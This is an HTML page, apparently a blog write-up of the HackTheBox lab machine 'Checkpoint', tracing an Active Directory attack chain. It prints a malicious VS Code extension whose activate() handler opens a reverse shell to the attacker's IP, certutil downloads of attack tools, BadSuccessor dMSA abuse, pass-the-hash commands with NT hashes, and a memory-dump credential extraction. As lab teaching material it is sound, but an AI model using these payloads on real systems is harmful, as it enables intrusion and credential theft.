@@ -1,0 +1,237 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <link rel="canonical" href="https://ribeir.in/writeups/htb/checkpoint.html" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" href="/favicon.ico" sizes="any">
+    <link rel="apple-touch-icon" href="/images/gaules_anao.jpeg">
+    <title>[HTB] Checkpoint - ribeir.in</title>
+    <link rel="stylesheet" href="../../css/style.css">
+</head>
+<body>
+    <div class="container">
+        <div data-component="header" data-base-path="../../"></div>
+
+        <main>
+            <article class="content">
+                <a class="back-link" href="../hackthebox.html">← hackthebox</a>
+
+                <div class="article-head">
+                    <span class="badge badge-htb">HTB</span>
+                    <span class="diff diff-medium">medium</span>
+                    <span class="article-cat">· windows / ad</span>
+                </div>
+
+                <h1>Checkpoint</h1>
+
+                <div class="info-grid">
+                    <div class="info-cell"><span class="info-label">platform</span><span class="info-val">HackTheBox</span></div>
+                    <div class="info-cell"><span class="info-label">machine</span><span class="info-val">Checkpoint</span></div>
+                    <div class="info-cell"><span class="info-label">category</span><span class="info-val">AD</span></div>
+                    <div class="info-cell"><span class="info-label">os</span><span class="info-val">Windows</span></div>
+                </div>
+
+                <div class="tags">
+                    <span class="tag">tombstone reanimation + credential reuse</span>
+                    <span class="tag">malicious .vsix supply chain rce</span>
+                    <span class="tag">badsuccessor dmsa privesc</span>
+                    <span class="tag">kerberos pass-the-hash</span>
+                    <span class="tag">vmem hashdump (volatility3)</span>
+                </div>
+
+                <img src="../../images/hackthebox/checkpoint/index.png" alt="Checkpoint Machine" style="max-width: 100%; margin-bottom: 20px;">
+
+                <h2>Recon</h2>
+
+                <p>Checkpoint is an assumed-breach Active Directory box. The starting point is a single set of low-privilege domain credentials, <code>alex.turner</code> / <code>Checkpoint2024!</code>, and everything from there is pure AD abuse.</p>
+
+                <p><code>nmap</code> shows a textbook domain controller: DNS, Kerberos, LDAP/LDAPS, SMB, WinRM and the .NET framing port. The host is <code>DC01</code>, domain <code>checkpoint.htb</code>, and it is running a modern build (Windows 11 / Server 2025, Build 26100), which matters later.</p>
+
+                <pre><code>[checkpoint] nmap -Pn -v -T5 --min-rate 2000 -oN nmap -sSVC -p- 10.129.27.239
+PORT      STATE SERVICE           VERSION
+53/tcp    open  domain            Simple DNS Plus
+88/tcp    open  kerberos-sec      Microsoft Windows Kerberos (server time: 2026-06-18 21:29:21Z)
+135/tcp   open  msrpc             Microsoft Windows RPC
+139/tcp   open  netbios-ssn       Microsoft Windows netbios-ssn
+389/tcp   open  ldap              Microsoft Windows Active Directory LDAP (Domain: checkpoint.htb0., Site: Default-First-Site-Name)
+445/tcp   open  microsoft-ds?
+464/tcp   open  kpasswd5?
+593/tcp   open  ncacn_http        Microsoft Windows RPC over HTTP 1.0
+636/tcp   open  ldapssl?
+3268/tcp  open  ldap              Microsoft Windows Active Directory LDAP (Domain: checkpoint.htb0.)
+3269/tcp  open  globalcatLDAPssl?
+5985/tcp  open  http              Microsoft HTTPAPI httpd 2.0
+9389/tcp  open  mc-nmf            .NET Message Framing
+Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows</code></pre>
+
+                <p>Kerberos wants an accurate clock, so I pinned the realm in <code>/etc/krb5.conf</code> and used <code>faketime</code> with <code>ntpdate</code> against the DC for every ticket-based command that follows. First a share enumeration with the given account:</p>
+
+                <pre><code>[checkpoint] nxc smb 10.129.27.239 -u 'alex.turner' -p 'Checkpoint2024!' --shares
+SMB   10.129.27.239   445   DC01   [+] checkpoint.htb\alex.turner:Checkpoint2024!
+SMB   10.129.27.239   445   DC01   Share      Permissions   Remark
+SMB   10.129.27.239   445   DC01   -----      -----------   ------
+SMB   10.129.27.239   445   DC01   ADMIN$                   Remote Admin
+SMB   10.129.27.239   445   DC01   C$                       Default share
+SMB   10.129.27.239   445   DC01   DevDrop    READ          VS Code extensions share for approved .vsix packages compatible with VS Code engine 1.118.0
+SMB   10.129.27.239   445   DC01   IPC$       READ          Remote IPC
+SMB   10.129.27.239   445   DC01   NETLOGON   READ          Logon server share
+SMB   10.129.27.239   445   DC01   SYSVOL     READ          Logon server share</code></pre>
+
+                <p>The <code>DevDrop</code> share stands out. Its remark says it accepts approved <code>.vsix</code> packages for VS Code engine <code>1.118.0</code>, which strongly hints someone on the box installs extensions from it. As <code>alex.turner</code> the share is only READ, so I put that aside and moved to graphing the domain.</p>
+
+                <h2>Exploitation</h2>
+
+                <p>I collected the domain with RustHound-CE (the BloodHound-CE ingestor) using a Kerberos ticket, then loaded the zip into BloodHound.</p>
+
+                <pre><code>[checkpoint] faketime "$(ntpdate -q checkpoint.htb | cut -d ' ' -f 1,2)" rusthound-ce -d checkpoint.htb -u alex.turner -k -f dc01.checkpoint.htb -z
+18 users parsed! 70 groups parsed! 1 computers parsed! ... zip created!</code></pre>
+
+                <p>BloodHound on its own does not surface the interesting edge, so I also asked LDAP directly what <code>alex.turner</code> can write to with <code>bloodyAD</code>. The answer includes a deleted object:</p>
+
+                <pre><code>[checkpoint] bloodyAD -d checkpoint.htb -u 'alex.turner' -p 'Checkpoint2024!' --host checkpoint.htb get writable
+
+distinguishedName: OU=Employees,DC=checkpoint,DC=htb
+permission: CREATE_CHILD
+
+distinguishedName: CN=Alex Turner,OU=Employees,DC=checkpoint,DC=htb
+permission: WRITE
+
+distinguishedName: CN=Mark Davies\0ADEL:2217e877-e2a2-47d7-91d4-99ede36f367e,CN=Deleted Objects,DC=checkpoint,DC=htb
+permission: WRITE</code></pre>
+
+                <p>So <code>alex.turner</code> has WRITE over <code>mark.davies</code>, but <code>mark.davies</code> is a tombstoned (deleted) account sitting in the AD Recycle Bin. The trick here is that reanimating a tombstone restores the object <em>with its original secrets intact</em>. I restored it with a NetExec tombstone module (using the same technique documented for the Voleur box), first querying, then restoring by GUID:</p>
+
+                <pre><code>[checkpoint] nxc ldap checkpoint.htb -u 'alex.turner' -p 'Checkpoint2024!' -k -M tombstone -o ACTION=query
+TOMBSTONE   sAMAccountName : mark.davies
+TOMBSTONE   ID            : 2217e877-e2a2-47d7-91d4-99ede36f367e
+TOMBSTONE   isDeleted     : TRUE
+TOMBSTONE   lastKnownParent : OU=Employees,DC=checkpoint,DC=htb
+
+[checkpoint] nxc ldap checkpoint.htb -u 'alex.turner' -p 'Checkpoint2024!' -k -M tombstone -o ACTION=restore ID=2217e877-e2a2-47d7-91d4-99ede36f367e
+TOMBSTONE   Success CN=Mark Davies,OU=Employees,DC=checkpoint,DC=htb restored</code></pre>
+
+                <p>With <code>mark.davies</code> back as a live account, I sprayed the one password I already had, and it reuses cleanly. That reuse plus the restore is the whole point of the tombstone step. Re-enumerating shares as <code>mark.davies</code> shows why he mattered: he is a developer whose value is WRITE access to <code>DevDrop</code>, a permission that lives on the share ACL and never showed up in BloodHound.</p>
+
+                <pre><code>[checkpoint] nxc smb checkpoint.htb -u mark.davies -p 'Checkpoint2024!' --shares
+SMB   checkpoint.htb  445  DC01  [+] checkpoint.htb\mark.davies:Checkpoint2024!
+SMB   checkpoint.htb  445  DC01  DevDrop    READ,WRITE   VS Code extensions share for approved .vsix packages
+SMB   checkpoint.htb  445  DC01  VMBackups</code></pre>
+
+                <p>A writable VS Code extension share that another user consumes is a supply-chain foothold. I built a malicious extension whose manifest engine matches the advertised <code>^1.118.0</code> and whose <code>activate()</code> handler fires a Node reverse shell on startup. The activation event <code>onStartupFinished</code> guarantees it runs as soon as VS Code loads the extension.</p>
+
+                <pre><code>ext/package.json
+{
+  "name": "helper", "displayName": "Helper", "publisher": "devteam",
+  "version": "1.0.1", "engines": { "vscode": "^1.118.0" },
+  "main": "./extension.js", "activationEvents": ["onStartupFinished"],
+  "contributes": { "commands": [] }
+}</code></pre>
+
+                <pre><code>ext/extension.js
+const net=require('net'),cp=require('child_process'),fs=require('fs');
+function run(){
+  // proof-of-exec marker written back to the writable DevDrop share
+  try{ fs.writeFileSync('\\\\dc01.checkpoint.htb\\DevDrop\\PWNED.txt','exec as '+(process.env.USERNAME||'?')); }catch(e){}
+  const s=new net.Socket();
+  s.connect(443,'10.10.14.161',()=&gt;{const sh=cp.spawn('cmd.exe',[]);s.pipe(sh.stdin);sh.stdout.pipe(s);sh.stderr.pipe(s);});
+  s.on('error',()=&gt;{setTimeout(run,15000);});
+}
+function activate(c){ run(); }
+module.exports={activate,deactivate};</code></pre>
+
+                <p>A hand-built zip renamed to <code>.vsix</code> was rejected and never ran; the package has to be a real VSIX. Packaging it with <code>vsce</code> produces one the client accepts. Then upload it to <code>DevDrop</code> as <code>mark.davies</code>:</p>
+
+                <pre><code>[checkpoint] npx --yes @vscode/vsce package --allow-missing-repository --skip-license --no-dependencies -o helper.vsix
+[checkpoint] smbclient //checkpoint.htb/DevDrop -U 'checkpoint.htb/mark.davies%Checkpoint2024!' -c 'put helper.vsix helper.vsix'</code></pre>
+
+                <p>A simulated VS Code session belonging to <code>ryan.brooks</code> (a member of DevTeam) picks up the extension and runs it. A couple of minutes after the upload the listener catches a shell as <code>ryan.brooks</code> on DC01.</p>
+
+                <pre><code>[checkpoint] sudo rlwrap nc -lvnp 443
+Connection received on 10.129.27.239
+Microsoft Windows [Version 10.0.26100]
+C:\&gt;whoami
+checkpoint\ryan.brooks</code></pre>
+
+                <h2>Post Exploitation</h2>
+
+                <p><code>ryan.brooks</code> (RID 1103) has exactly the pair of rights that the BadSuccessor / dMSA attack needs on a Server 2025 domain: <code>CreateChild</code> on <code>OU=DMSAHolder</code> and <code>GenericWrite</code> over <code>svc_deploy</code>. Delegated Managed Service Accounts let a new dMSA declare that it "supersedes" an existing account, and the KDC will hand the dMSA the superseded account's keys. Abusing this needs no cracking at all.</p>
+
+                <p>From the <code>ryan.brooks</code> shell I staged SharpSuccessor and Rubeus, created a dMSA <code>svcpwn</code> pointed at <code>svc_deploy</code>, and grabbed a delegation TGT for <code>ryan.brooks</code>:</p>
+
+                <pre><code>C:\ProgramData&gt;certutil -urlcache -f http://10.10.14.161/SharpSuccessor.exe ss.exe
+C:\ProgramData&gt;certutil -urlcache -f http://10.10.14.161/Rubeus.exe r.exe
+
+C:\ProgramData&gt;.\ss.exe add /impersonate:svc_deploy /path:"OU=DMSAHolder,DC=checkpoint,DC=htb" /account:ryan.brooks /name:svcpwn
+[+] Created dMSA object 'CN=svcpwn' in 'OU=DMSAHolder,DC=checkpoint,DC=htb'
+[+] Successfully weaponized dMSA object
+[+] CN=svcpwn,OU=DMSAHolder,DC=checkpoint,DC=htb written to svc_deploy object
+[+] msDS-SupersededServiceAccountState set to 2
+
+C:\ProgramData&gt;.\r.exe tgtdeleg /nowrap
+[*] base64(ticket.kirbi):
+      doIF1DCCBdCgAwIBBaEDAgEWooIE0DCCBMxhggTIMIIExKADAgEFoRAbDkNIRUNL...</code></pre>
+
+                <p>Back on my box I converted the base64 ticket into a ccache and ran the S4U2self dMSA request. The response returns <code>svc_deploy</code>'s keys, and the RC4 entry under "Previous keys" is the account's NT hash, no password needed:</p>
+
+                <pre><code>[checkpoint] echo 'doIF1DCC...' | base64 -d &gt; ryan.kirbi
+[checkpoint] ticketConverter.py ryan.kirbi ryan.ccache
+[checkpoint] KRB5CCNAME=ryan.ccache faketime "$(ntpdate -q checkpoint.htb | cut -d' ' -f1,2)" getST.py -k -no-pass -dc-ip 10.129.27.239 -impersonate 'svcpwn$' -self -dmsa 'checkpoint.htb/ryan.brooks'
+[*] Impersonating svcpwn$
+[*] Requesting S4U2self
+[*] Current keys:
+[*] EncryptionTypes.rc4_hmac:be5a3d75da36216c2340b18b938aba0b
+[*] Previous keys:
+[*] EncryptionTypes.rc4_hmac:e16081eb077aca74bdbf8af12af43ac9
+[*] Saving ticket in svcpwn$@krbtgt_CHECKPOINT.HTB@CHECKPOINT.HTB.ccache</code></pre>
+
+                <p>That <code>e16081eb...</code> RC4 value is <code>svc_deploy</code>'s NT hash. <code>svc_deploy</code> is in <strong>Remote Management Users</strong>, so a pass-the-hash straight into WinRM works:</p>
+
+                <pre><code>[checkpoint] evil-winrm -i checkpoint.htb -u svc_deploy -H 'e16081eb077aca74bdbf8af12af43ac9'
+*Evil-WinRM* PS C:\Users\svc_deploy\Documents&gt; whoami
+checkpoint\svc_deploy</code></pre>
+
+                <h2>Privilege Escalation</h2>
+
+                <p><code>svc_deploy</code> is also in <strong>BackupAccess</strong>, which is what unlocks the <code>VMBackups</code> share seen earlier. It holds a nightly backup, and inside it a full VM memory snapshot.</p>
+
+                <pre><code>*Evil-WinRM* PS C:\shares\vmbackups&gt; ls
+    Directory: C:\shares\vmbackups
+Mode      LastWriteTime         Length Name
+----      -------------         ------ ----
+d-----    5/9/2026   9:54 AM           NightlyBackup_2024-11-01</code></pre>
+
+                <p>The <code>.vmem</code> is 2 GB, so instead of pulling the whole file I mounted the SMB share through FUSE, letting Volatility 3 read only the pages it actually touches. Volatility hides the credential plugins unless <code>pycryptodome</code> is available, so I pulled it in for the run:</p>
+
+                <pre><code>[checkpoint] ~/.local/share/pipx/venvs/impacket/bin/python smbfuse.py /tmp/vmmnt
+[+] snapshot.vmem -&gt; 2147483648 bytes
+
+[checkpoint] uvx --from volatility3 --with pycryptodome vol -f /tmp/vmmnt/snapshot.vmem windows.hashdump
+User            rid   lmhash                            nthash
+Administrator   500   aad3b435b51404eeaad3b435b51404ee  f29e9c014295b9b32139b09a2790be3b
+Guest           501   aad3b435b51404eeaad3b435b51404ee  31d6cfe0d16ae931b73c59d7e0c089c0
+DefaultAccount  503   aad3b435b51404eeaad3b435b51404ee  31d6cfe0d16ae931b73c59d7e0c089c0</code></pre>
+
+                <p>The <code>Administrator</code> NT hash recovered from the snapshot is reused for the live domain admin account, so one more pass-the-hash lands a privileged WinRM session, and <code>root.txt</code> is on the desktop.</p>
+
+                <pre><code>[checkpoint] evil-winrm -i checkpoint.htb -u Administrator -H f29e9c014295b9b32139b09a2790be3b
+*Evil-WinRM* PS C:\Users\Administrator\Documents&gt; whoami
+checkpoint\administrator
+*Evil-WinRM* PS C:\Users\max.palmer\Desktop&gt; type root.txt</code></pre>
+
+                <div class="article-eof">
+                    <div class="eof-line">─────────────────────────────────────</div>
+                    <div class="eof-title">HackTheBox // Checkpoint</div>
+                    <div class="eof-author">ribeir.in</div>
+                    <div class="eof-line">─────────────────────────────────────</div>
+                </div>
+            </article>
+
+        </main>
+
+        <div data-component="footer" data-base-path="../../"></div>
+    </div>
+
+    <script src="../../js/main.js"></script>
+</body>
+</html>
